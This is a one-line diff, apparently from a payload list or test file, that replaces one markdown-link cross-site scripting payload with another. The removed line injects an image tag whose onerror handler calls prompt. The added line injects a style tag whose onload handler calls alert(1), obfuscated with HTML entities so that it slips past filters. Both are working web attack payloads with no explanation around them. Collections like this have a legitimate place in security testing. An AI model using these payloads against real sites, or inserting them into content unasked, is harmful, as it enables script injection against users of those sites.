@@ -1,1 +1,1 @@
-[XSS]("><img/src=@&#32;&#13; onerror = prompt('&#49;')
+[XSS]("><style/onload=&lt;!--&#09;&gt;&#10;alert&#10;&lpar;1&rpar;>)
